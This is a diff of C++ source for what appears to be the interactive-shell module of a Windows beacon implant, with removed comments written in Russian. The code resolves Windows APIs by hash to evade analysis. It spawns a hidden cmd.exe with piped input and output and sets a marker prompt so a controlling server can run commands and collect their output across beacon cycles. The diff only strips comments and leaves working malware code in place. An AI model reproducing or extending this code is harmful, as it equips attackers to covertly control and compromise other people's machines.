@@ -4,13 +4,6 @@
 #include "crt/vector.h"
 #include "crt/mymemory.h"
 
-// ---------------------------------------------------------------
-// (диагностический лог удалён — агент ничего не пишет на диск)
-// ---------------------------------------------------------------
-
-// ---------------------------------------------------------------
-// typedef'ы (уникальные имена, чтобы не конфликтовать с resolver.h/execute.h)
-// ---------------------------------------------------------------
 typedef BOOL   (WINAPI* fnCreatePipe)(PHANDLE, PHANDLE, LPSECURITY_ATTRIBUTES, DWORD);
 typedef BOOL   (WINAPI* fnReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
 typedef BOOL   (WINAPI* fnWriteFile)(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
@@ -22,9 +15,6 @@ typedef DWORD  (WINAPI* fnWaitForSingleObject)(HANDLE, DWORD);
 typedef BOOL   (WINAPI* fnCloseHandle)(HANDLE);
 typedef VOID   (WINAPI* fnSleep)(DWORD);
 
-// ---------------------------------------------------------------
-// Резолв API по хэшу (один раз)
-// ---------------------------------------------------------------
 struct ShellApi {
     fnCreatePipe           CreatePipe;
     fnReadFile             ReadFile;
@@ -67,11 +57,6 @@ static bool ResolveShellApi() {
     return true;
 }
 
-// ---------------------------------------------------------------
-// Маркер-промпт: задаём cmd.exe фиксированный промпт и детектим по нему
-// конец команды (не полагаясь на тайминги — медленные команды выдают
-// вывод с паузами).
-// ---------------------------------------------------------------
 #define PROMPT_MARKER "__EOL__>"
 #define PROMPT_MARKER_LEN 8
 
@@ -90,15 +75,10 @@ static bool EndsWith(const MyString& s, const char* suffix) {
     return true;
 }
 
-// ---------------------------------------------------------------
-// Состояние шелла (глобальное — процесс живёт между циклами бикона).
-// Без потока-читателя: вывод читается синхронно в ShellRead.
-// ---------------------------------------------------------------
-static HANDLE g_shellProc    = NULL;   // процесс cmd.exe
-static HANDLE g_shellInWrite = NULL;   // пишем команды сюда (stdin ребёнка)
-static HANDLE g_shellOutRead = NULL;   // читаем вывод отсюда (stdout ребёнка)
+static HANDLE g_shellProc    = NULL;
+static HANDLE g_shellInWrite = NULL;
+static HANDLE g_shellOutRead = NULL;
 
-// ---------------------------------------------------------------
 bool ShellStart() {
         if (!ResolveShellApi()) {  return false; }
         if (g_shellProc) {  return false; }
@@ -116,8 +96,7 @@ bool ShellStart() {
         A.CloseHandle(inWrite);
                 return false;
     }
-    
-    // дочерние концы остаются наследуемыми, родительские — нет
+
     A.SetHandleInformation(inWrite, HANDLE_FLAG_INHERIT, 0);
     A.SetHandleInformation(outRead, HANDLE_FLAG_INHERIT, 0);
 
@@ -126,7 +105,7 @@ bool ShellStart() {
     si.dwFlags     = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
     si.hStdInput   = inRead;
     si.hStdOutput  = outWrite;
-    si.hStdError   = outWrite;        // stderr -> stdout
+    si.hStdError   = outWrite;
     si.wShowWindow = SW_HIDE;
 
     PROCESS_INFORMATION pi = { 0 };
@@ -138,8 +117,7 @@ bool ShellStart() {
         A.CloseHandle(outRead); A.CloseHandle(outWrite);
         return false;
     }
-    
-    // дочерние концы в родителе больше не нужны
+
     A.CloseHandle(inRead);
     A.CloseHandle(outWrite);
     A.CloseHandle(pi.hThread);
@@ -148,24 +126,19 @@ bool ShellStart() {
     g_shellInWrite = inWrite;
     g_shellOutRead = outRead;
 
-    // дать cmd.exe напечатать баннер и выкинуть его, чтобы первый exec
-    // не вернул баннер вместо вывода команды
     A.Sleep(300);
     MyString banner;
     ShellRead(banner);
 
-    // маркер-промпт: по нему сервер детектит конец команды (и блокирует ввод,
-    // пока команда не завершилась)
     static const char setprompt[] = "prompt __EOL__$G\r\n";
     ShellWrite(setprompt, sizeof(setprompt) - 1);
     A.Sleep(200);
     MyString tmp;
-    ShellRead(tmp);   // выкидываем эхо смены промпта
+    ShellRead(tmp);
 
         return true;
 }
 
-// ---------------------------------------------------------------
 bool ShellWrite(const char* cmd, usize len) {
     if (!g_shellInWrite) {  return false; }
     DWORD written = 0;
@@ -173,9 +146,6 @@ bool ShellWrite(const char* cmd, usize len) {
         return ok != 0;
 }
 
-// ---------------------------------------------------------------
-// Синхронно вычитывает всё доступное из пайпа stdout и возвращает в out.
-// ---------------------------------------------------------------
 bool ShellRead(MyString& out) {
     if (!g_shellOutRead) {  return false; }
 
@@ -187,9 +157,9 @@ bool ShellRead(MyString& out) {
     for (;;) {
         avail = 0;
         if (!A.PeekNamedPipe(g_shellOutRead, NULL, 0, NULL, &avail, NULL))
-            break;   // труба порвана / нет данных
+            break;
         if (avail == 0)
-            break;   // пока ничего нет
+            break;
         DWORD want = avail > sizeof(tmp) ? sizeof(tmp) : avail;
         if (!A.ReadFile(g_shellOutRead, tmp, want, &n, NULL))
             break;
@@ -203,18 +173,13 @@ bool ShellRead(MyString& out) {
         return got;
 }
 
-// ---------------------------------------------------------------
-// Пишет команду и читает вывод до появления маркер-промпта (конец команды).
-// Не полагается на тайминги: медленные команды (powershell, systeminfo)
-// выдают вывод с паузами — читаем, пока не увидим маркер.
-// ---------------------------------------------------------------
 bool ShellExec(const char* cmd, usize len, MyString& out) {
     if (!g_shellInWrite) return false;
     if (!ResolveShellApi()) return false;
 
     if (!ShellWrite(cmd, len)) return false;
 
-    for (int i = 0; i < 300; i++) {   // 300 * 200ms = 60s максимум
+    for (int i = 0; i < 300; i++) {
         A.Sleep(200);
         MyString chunk;
         if (ShellRead(chunk)) {
@@ -223,7 +188,6 @@ bool ShellExec(const char* cmd, usize len, MyString& out) {
         }
     }
 
-    // убираем маркер-промпт из хвоста вывода
     usize olen = out.size();
     if (olen >= PROMPT_MARKER_LEN && EndsWith(out, PROMPT_MARKER)) {
         olen -= PROMPT_MARKER_LEN;
@@ -234,13 +198,11 @@ bool ShellExec(const char* cmd, usize len, MyString& out) {
         return !out.empty();
 }
 
-// ---------------------------------------------------------------
 bool ShellIsRunning() {
     if (!g_shellProc) return false;
     return A.WaitForSingleObject(g_shellProc, 0) != WAIT_OBJECT_0;
 }
 
-// ---------------------------------------------------------------
 void ShellStop() {
         if (!g_shellProc) {  return; }
 
